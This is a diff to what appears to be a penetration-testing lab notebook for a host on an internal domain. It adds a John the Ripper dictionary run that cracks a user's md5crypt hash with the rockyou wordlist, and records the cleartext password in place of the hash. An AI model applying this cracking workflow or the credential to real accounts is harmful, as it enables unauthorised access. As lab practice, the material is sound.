@@ -197,10 +197,30 @@ lainey.moore:$1$mERr$isugnYiHsjHT.i.tc2GDY
 DOMAIN=SYSCO.LOCAL
 IP=10.1.197.113
 USER=lainey.moore
-PASS='$1$mERr$isugnYiHsjHT.i.tc2GDY'
+PASS=Chocolate1
 %%
 
+#### Crack the hash
+
+```
+john hash_test --wordlist=/usr/share/wordlists/rockyou.txt
+Warning: detected hash type "md5crypt", but the string is also recognized as "md5crypt-long"
+Use the "--format=md5crypt-long" option to force loading these as that type instead
+Using default input encoding: UTF-8
+Loaded 1 password hash (md5crypt, crypt(3) $1$ (and variants) [MD5 128/128 ASIMD 4x2])
+Will run 5 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+Chocolate1       (?)     
+1g 0:00:00:00 DONE (2027-01-01 13:53) 2.222g/s 131200p/s 131200c/s 131200C/s beauty3..CONNIE
+Use the "--show" option to display all of the cracked passwords reliably
+Session completed. 
+```
+
+#### Access the Remote previlege
+![](assets/Pasted%20image%2020270101135538.png)
 ## Initial Access 
+
+
 
 ## Post Exploitation 
 ## Privilege Escalation 
